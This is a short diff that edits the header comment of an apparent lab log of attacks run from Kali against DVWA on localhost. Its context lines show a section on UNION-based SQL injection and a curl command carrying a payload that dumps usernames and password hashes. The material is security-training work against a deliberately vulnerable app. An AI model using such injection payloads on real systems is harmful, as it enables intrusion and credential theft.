@@ -1,4 +1,4 @@
-# Real attack output captured 2026-12-14T12:37:09Z from Kali against DVWA (localhost), security=low, authenticated.
+# Attack output captured 2026-12-14T12:37:09Z from Kali against DVWA (localhost), security=low, authenticated.
 
 ## 1. SQL injection (UNION) -> usernames + MD5 hashes
 $ curl -G --data-urlencode "id=1' UNION SELECT user, password FROM users-- -" --data Submit=Submit http://localhost/vulnerabilities/sqli/
